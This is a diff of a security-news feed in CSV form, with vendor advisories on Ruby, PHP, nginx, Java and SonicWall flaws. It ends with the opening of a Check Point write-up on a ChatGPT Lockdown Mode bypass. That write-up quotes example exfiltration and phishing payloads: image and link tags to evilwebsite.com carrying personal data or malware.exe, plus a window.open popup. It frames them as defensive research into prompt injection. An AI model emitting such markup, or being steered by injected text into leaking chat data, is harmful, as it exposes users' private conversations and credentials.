-772748382235,4b47a6c26a41,2026-11-20 20:24 UTC,Vulnerabilities & Patching,Cloudflare,Cloudflare Blog,Vulnerability Management; Network Security,Article,How Cloudflare WAF protects against ruby2shell (CVE-2026-132825),https://blog.cloudflare.com/ruby2shell-waf-protection/,Adding defense in depth with WAF attack score Memory corruption is usually only the first step,"On November 19, 2026, the Ruby team disclosed ruby2shell (CVE-2026-132825), a heap buffer overflow in the way Ruby changes the case of strings. Ruby rates the flaw Critical and says it is aware of proofs of concept that achieve remote code execution in some scenarios. Fixes shipped in Ruby 3.3.14, 3.4.13, and 4.0.10.
+772748382235,4b47a6c26a41,2026-11-20 20:24 UTC,Vulnerabilities & Patching,Cloudflare,Cloudflare Security,Vulnerability Management; Network Security,Article,How Cloudflare WAF protects against ruby2shell (CVE-2026-132825),https://blog.cloudflare.com/ruby2shell-waf-protection/,Adding defense in depth with WAF attack score Memory corruption is usually only the first step,"On November 19, 2026, the Ruby team disclosed ruby2shell (CVE-2026-132825), a heap buffer overflow in the way Ruby changes the case of strings. Ruby rates the flaw Critical and says it is aware of proofs of concept that achieve remote code execution in some scenarios. Fixes shipped in Ruby 3.3.14, 3.4.13, and 4.0.10.
 
 The reach is wide. Veria Labs reports that Ruby on Rails and classic-style Sinatra applications reach the bug in their default configuration, before any authentication. Self-hosted products that bundle Ruby, including GitLab, GitHub Enterprise Server, Mastodon, OpenProject, Discourse and Chatwoot, shipped an affected Ruby in their latest release at the time of disclosure.
 
@@ -15505,7 +15335,7 @@ Update self-hosted products that bundle Ruby, such as GitLab, GitHub Enterprise 
 Inventory your runtimes. The Zero Wire briefing includes a prompt you can give an AI agent to find every affected Ruby runtime in your infrastructure.
 
 Our WAF analysts will keep updating protections as new techniques appear. Follow the WAF changelog for rule updates."
-3843ce810931,a3d815e35bcf,2026-11-20 20:00 UTC,Vulnerabilities & Patching,Cloudflare,Cloudflare Blog,Network Security; Vulnerability Management; File Security,Article,How Cloudflare WAF helps protect against phpAfterShell and other critical PHP flaws,https://blog.cloudflare.com/phpaftershell-waf-protection/,"That rule already detected part of the phpAfterShell attack pattern before the vulnerability was disclosed, and on November 19 we updated its detection logic to cover phpAfterShell","On November 19, 2026, the security research company depthfirst disclosed phpAfterShell (CVE-2026-126714), a vulnerability in PHP's default file-based session handler that can lead to remote code execution. Under the Common Vulnerability Scoring System (CVSS) 4.0, it scores 9.2 out of 10 (Critical). The PHP project fixed it the same day in versions 8.2.36, 8.3.37, 8.4.28, 8.5.13, and 8.6.0. These releases fix 16 other security vulnerabilities, six of them also rated critical.
+3843ce810931,a3d815e35bcf,2026-11-20 20:00 UTC,Vulnerabilities & Patching,Cloudflare,Cloudflare Security,Network Security; Vulnerability Management; File Security,Article,How Cloudflare WAF helps protect against phpAfterShell and other critical PHP flaws,https://blog.cloudflare.com/phpaftershell-waf-protection/,"That rule already detected part of the phpAfterShell attack pattern before the vulnerability was disclosed, and on November 19 we updated its detection logic to cover phpAfterShell","On November 19, 2026, the security research company depthfirst disclosed phpAfterShell (CVE-2026-126714), a vulnerability in PHP's default file-based session handler that can lead to remote code execution. Under the Common Vulnerability Scoring System (CVSS) 4.0, it scores 9.2 out of 10 (Critical). The PHP project fixed it the same day in versions 8.2.36, 8.3.37, 8.4.28, 8.5.13, and 8.6.0. These releases fix 16 other security vulnerabilities, six of them also rated critical.
 
 Cloudflare’s web application firewall (WAF) blocks known phpAfterShell attack patterns, including for customers on the Free plan. The protection comes from a PHP remote code execution rule we first deployed in October 2026 for the php2shell vulnerabilities. That rule already detected part of the phpAfterShell attack pattern before the vulnerability was disclosed, and on November 19 we updated its detection logic to cover phpAfterShell. The rule is part of both the Cloudflare Free Managed Ruleset and the Cloudflare Managed Ruleset, is enabled by default, and its default action is Block.
 
@@ -15983,7 +15813,7 @@ While BOD 26-04 applies only to FCEB agencies, CISA encourages all organizations
 
 Aware of an exploited vulnerability not currently listed in the KEV Catalog? Submit it for potential addition through CISA’s KEV Nomination Form. Potential KEV additions must have a CVE ID, evidence of exploitation, and clear mitigation guidance."
 a1d974387081,14fbbe632150,2026-11-20 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management; Network Security,Article,"SonicWall Warns Gen 6 Firewalls Won't Get Security Patches, Even for Critical Flaws",https://news.google.com/rss/articles/CBMigAFBVV95cUxQSXNtUm0yZU9ic2pHUkd3UnU5b0NWOFF6VGdRSDBtaVMyUmlKV0g2ZVdtckt3SXpVSjhiSVpTTHZpd0lxZHhHVlhhVm82UzdLZmpPeFM0MktQX3NJbC13VHBGNkc1WVJScFBjMnJiR2M3cVZqSERBZWk1NVU4Yjg1Mg?oc=5,,
-d1432ea077df,a3d815e35bcf,2026-11-20 01:58 UTC,Vulnerabilities & Patching,Cloudflare,Cloudflare Blog,Server & Workload Protection; Vulnerability Management,Article,"nginx2root: Five new nginx vulnerabilities, and how Cloudflare protects origins from the worst of them",https://blog.cloudflare.com/nginx2root/,"But if your nginx server is reachable only through Cloudflare's proxy, attackers cannot reach the vulnerable code paths for the most serious of these bugs, giving you protection...","On November 18, 2026, F5 and nginx.org disclosed ten vulnerabilities in nginx. Five of them, detailed by the Xint research team and published under the name nginx2root, are memory corruption flaws that an unauthenticated attacker can use to crash an nginx worker or, per Xint's research, run commands on the server. Xint also found a Linux kernel bug that turns that foothold into root on the host, including from inside a Docker container. Other teams found the two HTTP/2 bugs independently: F5 also credits Rapid7, Wiz Research and Ikotas Labs for CVE-2026-123007, and Metnir, Wiz Research, and Palo Alto Networks Unit 42 for CVE-2026-123633.
+d1432ea077df,a3d815e35bcf,2026-11-20 01:58 UTC,Vulnerabilities & Patching,Cloudflare,Cloudflare Security,Server & Workload Protection; Vulnerability Management,Article,"nginx2root: Five new nginx vulnerabilities, and how Cloudflare protects origins from the worst of them",https://blog.cloudflare.com/nginx2root/,"But if your nginx server is reachable only through Cloudflare's proxy, attackers cannot reach the vulnerable code paths for the most serious of these bugs, giving you protection...","On November 18, 2026, F5 and nginx.org disclosed ten vulnerabilities in nginx. Five of them, detailed by the Xint research team and published under the name nginx2root, are memory corruption flaws that an unauthenticated attacker can use to crash an nginx worker or, per Xint's research, run commands on the server. Xint also found a Linux kernel bug that turns that foothold into root on the host, including from inside a Docker container. Other teams found the two HTTP/2 bugs independently: F5 also credits Rapid7, Wiz Research and Ikotas Labs for CVE-2026-123007, and Metnir, Wiz Research, and Palo Alto Networks Unit 42 for CVE-2026-123633.
 
 nginx is an HTTP web server that also serves as reverse proxy, content cache, load balancer, TCP/UDP proxy server, and mail proxy server. nginx runs a large share of the world's web servers, so this is a patch-now event. But if your nginx server is reachable only through Cloudflare's proxy, attackers cannot reach the vulnerable code paths for the most serious of these bugs, giving you protection while you update your servers.
 
@@ -23660,7 +23490,7 @@ The opportunity is to make this work routine: finding vulnerabilities in the sof
 Stay in touch
 
 Hi there! We are Nir Ohfeld and Tomer Schwartz from the Wiz Research Team (@wiz_io). We are a group of veteran white-hat hackers with a single goal: to make the cloud a safer place for everyone. We focus on finding new attack vectors in cloud software and uncovering isolation issues in the systems organizations depend on. We would love to hear from you on X or at research@wiz.io."
-001767259b98,a3d815e35bcf,2026-11-18 14:52 UTC,Vulnerabilities & Patching,Cloudflare,Cloudflare Blog,Vulnerability Management; Network Security,Article,How Cloudflare WAF helps protect against Java4Shell (CVE-2026-114938),https://blog.cloudflare.com/java4shell-waf-protection/,"Calif reported developing its first working local exploit in about three hours with the help of AI agents, so we expect other attackers to build exploit chains quickly","On November 17, 2026, the security research company Calif disclosed Java4Shell (CVE-2026-114938), a memory-corruption vulnerability in the Base64 decoder of OpenJDK, the most widely used Java runtime. Under the Common Vulnerability Scoring System (CVSS) 4.0, it scores 9.2 out of 10 (Critical). The flaw affects Java. OpenJDK published a security advisory and Oracle released patched builds in its November 2026 Critical Patch Update the same day, at 21:00 UTC.
+001767259b98,a3d815e35bcf,2026-11-18 14:52 UTC,Vulnerabilities & Patching,Cloudflare,Cloudflare Security,Vulnerability Management; Network Security,Article,How Cloudflare WAF helps protect against Java4Shell (CVE-2026-114938),https://blog.cloudflare.com/java4shell-waf-protection/,"Calif reported developing its first working local exploit in about three hours with the help of AI agents, so we expect other attackers to build exploit chains quickly","On November 17, 2026, the security research company Calif disclosed Java4Shell (CVE-2026-114938), a memory-corruption vulnerability in the Base64 decoder of OpenJDK, the most widely used Java runtime. Under the Common Vulnerability Scoring System (CVSS) 4.0, it scores 9.2 out of 10 (Critical). The flaw affects Java. OpenJDK published a security advisory and Oracle released patched builds in its November 2026 Critical Patch Update the same day, at 21:00 UTC.
 
 The vulnerability lets a remote attacker with no credentials send malformed Base64 data to a Java application and overwrite memory next to the decoded output. Calif turned that overwrite into a leak of heap memory, similar to Heartbleed, and into remote code execution. Calif demonstrated pre-authentication remote code execution against Keycloak, Atlassian Jira, Atlassian Confluence, JFrog Artifactory, Jenkins and PingFederate in their default configurations, and post-authentication remote code execution against Apache Kafka, Apache Solr, Elasticsearch, Gerrit, and Spinnaker.
 
@@ -37048,17 +36878,17 @@ a80c915317be,cc151ef5bac0,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicW
 4adb5333a608,cc151ef5bac0,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management; Identity Security Posture Management,Article,SonicWall SonicOS CVE-2026-19868: Exploited SSLVPN Flaw Can Bypass SAML-Enforced MFA,https://news.google.com/rss/articles/CBMijAFBVV95cUxQSy10N1ItVm5XXzBlakpncmhjLTA3Q1R2ZG9rYVlIMWEyV3lPbkd5NHRyT1E5QWVsSWRrSU90ai11aEFiTFRYMHhyUDR4WnRpdHBfMFBwdEY4YUdhZ1JFSEQ5TnNpZHYzLWR0MVRuTjJGQXNSNzhmSHNWY2lPTXdMNU1rUlB2aEo3cUNBWA?oc=5,,
 8ed04b592a8e,cc151ef5bac0,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Identity Security Posture Management,Article,CISA Flags SonicWall SonicOS MFA Bypass Flaw Amid Reports of Possible Exploitation,https://news.google.com/rss/articles/CBMihAFBVV95cUxPUjlURm1XclVha3VlWUM0UTVVWFFXTVRueUdLUXdaWVVOa1pHZ0xZNDNqeVdRdktkdVlWbGJ2MV9wZW5IeVAzeUw3NzJBQlVTTG5pTjFKMUtqYl9RZTEzNWRfSEdFTjVnNl9QNHdfM0VKdWtIYmJEaXpZdTc2SXAzM1plaUE?oc=5,,
 810ec88838f9,810ec88838f9,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,N/A,Article,"Cybersecurity News: New SonicWall flaw, WorkOS accidental AI breach, Bogota bomb hoax email",https://news.google.com/rss/articles/CBMisgFBVV95cUxORmx4MnQwNHA5U0RuQmRac1FiZ1QzaHAzUFN6VnZqbFlJcmMwbmNCakNNMnVTVFhKQ0p1OEs3NzNFbno1RXFPdExXZDVWWk84NmR1cm43aVYxckgyaE5jUnJNY0ZEV0JqN3ZBYlh3bGJxNkphRTZLby01OFA1TjFEZFpDWVFkMTZtR0VxWTBGYVAwaTVJMXFUNGFid2c5WXAydzRacm1XN1J1QllnSldQZWVn?oc=5,,
-d1a7397f9747,cc151ef5bac0,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management; Identity Security Posture Management; Network Security,Article,Exploited SonicWall SSL-VPN flaw lets attackers bypass SAML-enforced MFA (CVE-2026-19868),https://news.google.com/rss/articles/CBMiywFBVV95cUxOMEpWTzNXbkQzbmdZTmI2WE5Da2J4QzZXVURIX3R2NEdvMmRlcWtMZU5MeGpoSDhJUGtSWTlNVktHQXgyQkFDbW9YQ29XMkl6UG5tRThicEM4bjJTQ19oRHE4akowLURwOHBycDVRaHkzNmt0VW56dmV3T3l2RGw3d2NpTUtMZFVrcGVaRHNSOHFibmtucmxyVHhLN1NuU0Vqbk1Oa3pabWFMd0FuZmNWcS1peHFYWW9ndi1BdjlBbXhEUC1Hc2x0M1JRRQ?oc=5,,
-1db981c1c783,1db981c1c783,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management; Identity Security Posture Management,Article,SonicWall MFA bypass flaw added to CISA exploited vulnerabilities list,https://news.google.com/rss/articles/CBMioAFBVV95cUxPSGFteEd3Z0RfV1Aybl94eDlVeXRxd0w5U1AzOW1IUW5mYUlqMnJvYTYwVVZ4Z05yZUZFSzRkdEpkUjFkSGdoOUFvVm92Z1l3dTJpMVQteXBjeEhmcGNSN3VGZG5KZWgtRFA1MGh3X3M0NktkNWxseEc5Zms3T0ZiWkpRaXJZTEFhZDNyRm9PSmVwNkZOM0dRR2Q5ekVsNGc2?oc=5,,
 0453b93eab3d,0453b93eab3d,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Identity Security Posture Management; Network Security; Vulnerability Management,Article,SonicWall Warns of Actively Exploited SSL-VPN Vulnerability That Bypasses SAML and MFA Protection,https://news.google.com/rss/articles/CBMiigFBVV95cUxNZ0RyUmFKdlpWb0hsbEh2amI1TmtNbjhtRVR3bjV3UkJtOUNhQ0p6ei1va090ZHJwMHRTV0lqOFFhcWVPRGdiRWdhNGZvYjlyZ245MUNUTnhITE0td1h1eFdMakJ3RzB2RmtJV2pCdzc4R0JtZ2JLQ0xsZWZjOWFyNmVjRkJXQzFSRnfSAY8BQVVfeXFMT0pRcTk2bTI4R2tQUEdkel9PMjBaQ0lkRTZsV1B5WmYyeXZrNTF6LTZXcjJuY0F1dm9uR2Fubnh3TXo4NXNkRU4wMUxMRDJZX2JqbXV5Z0FoMkNQd1d2WnhhbXZsekdXOTdQOGMtLXdyVEs4WHp1cUxhSzZ2eF9YbmZ4NmRNYnRpU1ZZRjhDLTA?oc=5,,
 7161c815bf69,7161c815bf69,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Identity Security Posture Management; Vulnerability Management,Article,CISA Adds Exploited SonicWall SSLVPN Authentication Bypass to KEV: What Admins Must Fix,https://news.google.com/rss/articles/CBMiqwFBVV95cUxQdi10cXYtUXlybERhbmxSNEppQUZvalowZnExR3ZfdHdaTlBkRE1GUTY2d2JfeW5JdzFRT3J3RFlGOUY1aE03alRlSWVEa2daZUYxNzdxek9raGh1cmtKQ3RGZC1mekVEWFlWZEd0bEJDZm9CcFlZcDVEUURjVV9oLUljLS1IVUNxeWpYWkhwSlh4c3JyNGhBME5MVi1CSll4QU9qUFdWSTd5Vzg?oc=5,,
+d1a7397f9747,cc151ef5bac0,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management; Identity Security Posture Management; Network Security,Article,Exploited SonicWall SSL-VPN flaw lets attackers bypass SAML-enforced MFA (CVE-2026-19868),https://news.google.com/rss/articles/CBMiywFBVV95cUxOMEpWTzNXbkQzbmdZTmI2WE5Da2J4QzZXVURIX3R2NEdvMmRlcWtMZU5MeGpoSDhJUGtSWTlNVktHQXgyQkFDbW9YQ29XMkl6UG5tRThicEM4bjJTQ19oRHE4akowLURwOHBycDVRaHkzNmt0VW56dmV3T3l2RGw3d2NpTUtMZFVrcGVaRHNSOHFibmtucmxyVHhLN1NuU0Vqbk1Oa3pabWFMd0FuZmNWcS1peHFYWW9ndi1BdjlBbXhEUC1Hc2x0M1JRRQ?oc=5,,
+1db981c1c783,1db981c1c783,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management; Identity Security Posture Management,Article,SonicWall MFA bypass flaw added to CISA exploited vulnerabilities list,https://news.google.com/rss/articles/CBMioAFBVV95cUxPSGFteEd3Z0RfV1Aybl94eDlVeXRxd0w5U1AzOW1IUW5mYUlqMnJvYTYwVVZ4Z05yZUZFSzRkdEpkUjFkSGdoOUFvVm92Z1l3dTJpMVQteXBjeEhmcGNSN3VGZG5KZWgtRFA1MGh3X3M0NktkNWxseEc5Zms3T0ZiWkpRaXJZTEFhZDNyRm9PSmVwNkZOM0dRR2Q5ekVsNGc2?oc=5,,
 f8eca8fd7be6,f8eca8fd7be6,2026-11-09 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management,Article,SonicWall discloses pair of vulnerabilities in end-of-life Global Management System,https://news.google.com/rss/articles/CBMiwgFBVV95cUxPUW5QRWJ1SENvdU5VWFRqd1Z0SklXejhVWnBuM2NXNDVrX1g5Yk1YcG9WbjdSSzcwRlpWeW85TlZDRVI3b05rNzRzeUFrU0pNLW1CR1hmZDRsdFpONWVpM3JPRFNmN2RldW5SeUhaeEpBX1lrVkZWYS1rYUVldkJDSGZ2eTNDWHR1eGdYcmlGQUJXNGtELWx6ZFRobERaUXJURmZJdlE0SFlHb2o3M3hjRWRVOER5TUNyck5jTzdPb3RXdw?oc=5,,
+11aadddb5a8b,cc151ef5bac0,2026-11-07 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Network Security; Vulnerability Management,Article,SonicWall Patches Exploited SonicOS Vulnerability That Weakens VPN Logins,https://news.google.com/rss/articles/CBMimAFBVV95cUxOMVpieUU3dU52OTZtdEpXdnVOTDYwZDV0UFRBUy15YkFldzB1NmJFbFphRmRNWUZZSzdOSmNvczdLZks4V1pCNFlrbXMzUkZVVVk2VTNNNVd4ZElWSmdjZGdMQ2NKUzBwZmFWeU9xalRzdDJVODYwYk92d3lhQVJ6T295bm1USks1ZFB4WVNzMVlxaGlrWWxyTQ?oc=5,,
 eb03aba7215c,a8e55f8a9713,2026-11-07 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Identity Security Posture Management; Network Security,Article,WARNING: SonicWall SSL VPN Flaw Exploited To Bypass MFA,https://news.google.com/rss/articles/CBMijAFBVV95cUxPN0pNY19vNS14UHVYZTdUc3VVMkRES1ZybnhfRElvTzRfV01pLXQtWmVTaVo0VU9EZWZlaGxxUllaSWIyRnI1R0tRNzhGM2NvakVLRXB6OWc0M3RMWXNybURKeWhnV1RXbVJYX3o3b1RKUVVNRzRuVnZMdEN0eUFRaXd5aHdqd1hLMXdaMg?oc=5,,
 97f64d858ae4,cc151ef5bac0,2026-11-07 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management,Article,U.S. CISA adds SonicWall SonicOS SSLVPN flaw to its Known Exploited Vulnerabilities catalog,https://news.google.com/rss/articles/CBMi1gFBVV95cUxQUTdFX3F1STJZTC1SaU5TQzkxSHZBSHdNcy1zcUgxSTM4T3ZCT0RnQ181NzBWQ3VDWmMxeU5NZVZZa0EyYUotYlcySm5FNDlOUDhaRHhFYVNBeWhGVmFSTXNycWY2VHo3ZjBmbDJXdWJNTGlMYWxPLUdtNVFJcVhqTFNmbTFDUUN5bXZ2Z093a01vSUY4NWlfWmx2eHlNVWRrWG9FelRLY2phUE9acExMUFZET28zTnNZTTdyQjA2X2pfdi1rYXdmdEdLMU5tdlpfRG9rVU130gHbAUFVX3lxTFBQRGZBVkFVQXU5aHltV2V6NzdMN0hsZzdUN211aE5OMy1PcXMwbHJoQkxpek5KcFV1UG16MHpNU0xzX2pvYVJzVUxUTXJXWm84QXZUcHZsX1hBYVZSS1NOTDNmU3hteGhsZnRPaGh2VDBRLUxxNy1fVzhMbHU3c0xyeXQ1aHc5TUhyYTJhZzZGYU93eEs5Z2ZzaG9XakhfTzhVb2FndENXZjhpc3Z6TjU1a1ZCam1oY2ZZT3ZKNlN0SVdiZjY3cUQ4VTZ6YTFVd2hzd09TUHpwV3Jxdw?oc=5,,
-11aadddb5a8b,cc151ef5bac0,2026-11-07 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Network Security; Vulnerability Management,Article,SonicWall Patches Exploited SonicOS Vulnerability That Weakens VPN Logins,https://news.google.com/rss/articles/CBMimAFBVV95cUxOMVpieUU3dU52OTZtdEpXdnVOTDYwZDV0UFRBUy15YkFldzB1NmJFbFphRmRNWUZZSzdOSmNvczdLZks4V1pCNFlrbXMzUkZVVVk2VTNNNVd4ZElWSmdjZGdMQ2NKUzBwZmFWeU9xalRzdDJVODYwYk92d3lhQVJ6T295bm1USks1ZFB4WVNzMVlxaGlrWWxyTQ?oc=5,,
 c000a9fd8939,c000a9fd8939,2026-11-07 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Identity Security Posture Management; Vulnerability Management; Network Security,Article,Hackers Exploit SonicWall SSL-VPN Vulnerability to Bypass Multi-Factor Authentication in Active Attacks,https://news.google.com/rss/articles/CBMiZEFVX3lxTE9ZaHJKUVotLU5PVjBUdUN0NWpBRkhUYTFmWmNYdVVqVWFjazluRTRqR0d5aF9hdnVJT0tmdWNuemVyc3dqWFRPUjlwWEdlUllxOWNzbmNJb3pNc3FNYkE1YWZzVlHSAWpBVV95cUxOMmdaRjR5VjBWNjROV3c5cFBVR3lxX0hVMU1tWGhBa0tWQ0NJa2w4a3pOdnFGUnJqTXhtZEEtRFVRZ05VVlRBWVJkbDZVbGp6MURueTlzNEkya1picFlnWE85OFBGY0JkLURB?oc=5,,
-eb3b6803929b,eb3b6803929b,2026-11-06 08:00 UTC,Vulnerabilities & Patching,,OpenAI Blog,AI Security; Vulnerability Management,Article,Partnering with Hacktron to find vulnerabilities in OpenAI’s systems,https://openai.com/index/partnering-with-hacktron,,
 de2098d46226,cc151ef5bac0,2026-11-06 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Identity Security Posture Management; Network Security,Article,SonicWall warns of new SSL-VPN MFA bypass flaw exploited in attacks,https://news.google.com/rss/articles/CBMitgFBVV95cUxQY3hlZ3RJWWlDSHZ2X0JBVHhkSEx5cW9fRFNWV2tXczJWT2hmaGJ6THFBWHBUNmpkTXJmR0tpN1NXcWcyMmJ6QXBNY1daTDk4Y3VMenVXWHU3S2g5NUN2Y01VZFZiUUQ5Zk5Da1gzb3NHY2lfcW12clRyakRsckFCZ2diZVd1X1ZiWUhsNnhTbWpVM3VKM0dCSlJGVl9welozVUFOeTRKams3Z2lIR2ZIV19iZmVlQQ?oc=5,,
+eb3b6803929b,eb3b6803929b,2026-11-06 08:00 UTC,Vulnerabilities & Patching,,OpenAI Blog,AI Security; Vulnerability Management,Article,Partnering with Hacktron to find vulnerabilities in OpenAI’s systems,https://openai.com/index/partnering-with-hacktron,,
 4d4e3f492aa5,4d4e3f492aa5,2026-11-06 14:32 UTC,Vulnerabilities & Patching,,Risky Business News,Vulnerability Management; AI Security; Endpoint Security,Podcast,"OpenSSH auth bypass bug hits Alpine Linux, OperWRT",https://risky.biz/RBNEWS630/,"OpenSSH auth bypass bug hits Alpine Linux, OperWRT 0:00 / 9:30 Subscribe Brought to you by Sublime Security Agentic AI that stops email attacks at adversary speed Show notes...","Risky Bulletin Podcast
 
 November 06, 2026
@@ -37092,180 +36922,3 @@ Agentic AI that stops email attacks at adversary speed
 Show notes
 
 Risky Bulletin: Some OpenSSH instances take any password longer than 256 characters"
-1f7ac26a26ee,1f7ac26a26ee,2026-11-05 15:15 UTC,Vulnerabilities & Patching,,Infosecurity Magazine,Vulnerability Management; Network Security,Article,Zyxel Switch Patch Missed Flaw Behind Wave of Attacks,https://www.infosecurity-magazine.com/news/zyxel-gs1900-patch-missed-flaw/,"A flaw in Zyxel GS1900 switch firmware has been found to survive a June security update, raising questions about whether that patch fixed the vulnerability exploited in attacks...","A flaw in Zyxel GS1900 switch firmware has been found to survive a June security update, raising questions about whether that patch fixed the vulnerability exploited in attacks on 996 switches in 48 countries.
-
-Firmware security company Binarly detailed the finding in research published on November 3, linking it to an exploit that threat intelligence firm GreyNoise had described in September. The vulnerability now carries a new identifier, CVE-2026-107441. It is an out-of-bounds write flaw in the switches' web management program that can allow an unauthenticated attacker to run operating system (OS) commands with root privileges.
-
-The attacks had originally been tied to CVE-2026-7273, which Zyxel fixed on June 16 and described as a stack-based buffer overflow in the same program, rated 8.8. On September 21, GreyNoise reported that an attacker had exploited that flaw against 996 Zyxel GS1900 switches in 48 countries, taking switch configurations, hashed root credentials and networking information.
-
-The US Cybersecurity and Infrastructure Security Agency (CISA) added CVE-2026-7273 to its Known Exploited Vulnerabilities (KEV) catalog the same day.
-
-Read more on network device zero-days: Critical Cisco Catalyst SD-WAN Zero-Day Under Active Exploitation
-
-June Fix Left Vulnerable Code in Place
-
-Binarly analyzed an obfuscated Python exploit that matched the one GreyNoise described. On September 28, the researchers confirmed that all 10 firmware releases shipped as the June fix remained vulnerable to it.
-
-Binarly said the June change added a check, but the check ran only after the unsafe copy had already occurred. The researchers wrote that the change ""does not address the vulnerability.""
-
-The firm offered two explanations. Either the June patch, its description and its Common Vulnerability Scoring System (CVSS) score were incorrect, or the attacks used a different flaw and CISA's link to CVE-2026-7273 would be wrong.
-
-Either way, Binarly said, all 10 releases advertised as fixes contain the vulnerable code.
-
-Severity Disputed as Zyxel Ships New Firmware
-
-Zyxel rates CVE-2026-107441 at 8.8 and says an attacker must be on the local network to exploit the vulnerability, while Binarly rates it 9.8 and says exploitation requires only network access to the switch's management service.
-
-Binarly said it notified Zyxel on September 29. Zyxel confirmed the flaw on October 11, released a fix on October 22 and published its advisory on November 3.
-
-The flaw affects ten GS1900 models. On the GS1900-8, for example, firmware 2.90(AAHH.2)C0 and earlier is affected and 2.90(AAHH.3)C0 contains the fix.
-
-Zyxel told users to install the updates ""for optimal protection."" Its advisory lists the June releases among the affected versions, so switches last updated in June still need the new firmware."
-d4fc0f3f15b8,d4fc0f3f15b8,2026-11-05 14:00 UTC,Vulnerabilities & Patching,Check Point,Check Point Research,Data Security Posture Management; AI Security; Endpoint Security; Email and Collaboration Security,Article,"ChatGPT Lockdown Mode Bypass: Phishing, Malware Delivery, and Silent Data Exfiltration",https://research.checkpoint.com/2026/chatgpt-lockdown-mode-bypass-phishing-malware-delivery-and-silent-data-exfiltration/,"Check Point Research discovered a vulnerability that allowed attackers to bypass Lockdown Mode, rendering its core protections ineffective","Research by: Alexey Bukhteyev
-
-Key Takeaways
-
-OpenAI recently introduced Lockdown Mode, an optional advanced security setting designed to protect sensitive user data from prompt injection-based exfiltration attacks.
-
-Check Point Research discovered a vulnerability that allowed attackers to bypass Lockdown Mode, rendering its core protections ineffective.
-
-The vulnerability exposes a wide attack surface, enabling silent exfiltration of entire chat history, credential theft via phishing, and malware delivery.
-
-In ChatGPT Classic, the attack requires zero user interaction: simply having a conversation is enough to trigger silent data exfiltration.
-
-Introduction
-
-Earlier this year, Check Point Research disclosed a security flaw in ChatGPT’s code-execution runtime that allowed sensitive conversation data to be silently exfiltrated to an attacker-controlled server through DNS tunneling, a hidden outbound channel that bypassed the runtime’s network isolation. A fix for this issue was promptly deployed.
-
-Moreover, OpenAI later introduced a new security feature: Lockdown Mode.
-
-Lockdown Mode is an optional advanced security setting for logged-in ChatGPT users. Its purpose is to reduce the risk that a prompt-injection attack can exfiltrate sensitive data by causing ChatGPT or one of its tools to make outbound web, app, connector, or file-download requests. A classic example, described in OpenAI’s own write-up on URL safety, is an attacker tricking the AI into loading a link such as attacker.example/collect?data=<private data> — the private data ends up in the attacker’s server logs even though nothing suspicious ever appears in the chat.
-
-Recognizing that prompt injection remains a persistent risk regardless of implemented guardrails, Lockdown Mode mitigates it by cutting off the channels through which data could leave the conversation. When enabled, it restricts live web access to cached content, blocks the loading and display of images from the internet, disables network requests from Canvas-generated code, and turns off Deep Research, Agent Mode, live connectors, and file downloads.
-
-Figure 1 – ChatGPT Lockdown Mode notification displayed when Canvas tries to access an external resource.
-
-We found a vulnerability in ChatGPT that allowed an attacker to bypass Lockdown Mode and perform covert exfiltration of chat data to an external server.
-
-Video 1 – The entire chat history was transferred to a third-party server without any notification, bypassing Lockdown Mode.
-
-Potential attack scenarios involving this vulnerability were not limited to chat data leakage. The vulnerability allowed for manipulation of the ChatGPT Classic interface, including displaying popup windows with arbitrary content, opening the door to a wide range of phishing attacks.
-
-The attack could be carried out in several ways: through a malicious prompt, a malicious GPT, or a shared chat.
-
-The following sections cover the technical details behind the vulnerability and walk through the possible exploitation scenarios.
-
-Technical Details
-
-On February 2026, OpenAI added the HTML page preview feature into ChatGPT code blocks. It looks like the following:
-
-Figure 2 – HTML page preview in ChatGPT.
-
-Of course, the implementation includes several safeguards around this feature, since rendering user-controlled HTML with JavaScript inside the ChatGPT interface could otherwise create a direct path for private-data exfiltration.
-
-The most obvious attack scenarios include:
-
-Embedding an external image whose URL includes data from the chat:<img src=""<https://evilwebsite.com/?q=personal_data>"" /> If such images could be rendered, an attacker could trigger zero-click exfiltration of private data.
-
-Embedding an external link: <a href=""<https://evilwebsite.com/malware.exe>"">Download ChatGPT update</a> This would allow attackers to place convincing social-engineering lures directly inside the ChatGPT interface and distribute them through shared chats.
-
-Opening a popup window with an arbitrary URL, either through a link with the target=""_blank"" directive:<a href=""<https://evilwebsite.com/>"" target=""_blank"">Click me</a> or through JavaScript:window.open(""<https://evilwebsite.com/>"", ""_blank"", ""width=380,height=260""); This scenario would be especially risky in the ChatGPT Classic client, where users may perceive the popup as part of the trusted application context.
-
-Reading cookies or localStorage data for chatgpt.com. This would create a session-compromise risk.
-
-These scenarios are effectively mitigated through several layers of isolation and runtime enforcement.
-
-The rendered HTML is placed inside a sandbox, separating user-controlled content from the main ChatGPT application context, preventing the rendered page from directly accessing the parent document, ChatGPT UI state, cookies, or localStorage associated with chatgpt.com.
-
-All attempts by the page to send data to an external resource, or load remote images, scripts, links, or open arbitrary external URLs are intercepted by the sandbox and surfaced as warnings:
-
-Figure 3 – ChatGPT displays approval dialogs when a rendered HTML page attempts to access an external resource or when a user clicks an external link.
-
